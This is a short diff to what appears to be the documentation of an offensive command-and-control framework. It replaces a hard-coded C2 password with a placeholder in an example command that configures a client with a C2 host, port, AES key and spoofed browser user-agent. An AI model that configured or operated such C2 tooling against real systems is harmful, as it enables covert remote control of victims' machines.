@@ -35,7 +35,7 @@ you can use [BlackObsidianC2](https://github.com/grisuno/BlackObsidianC2) or Laz
   --client-id win10-pro \
   --c2-host 192.168.1.10 \
   --c2-user AdminC2 \
-  --c2-pass "P@ssw0rd_Secret_2025" \
+  --c2-pass "CHANGE_ME_C2_PASS" \
   --c2-port 8443 \
   --aes-key aabbccddeeff00112233445566778899aabbccddeeff00112233445566778899 \
   --user-agent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" \
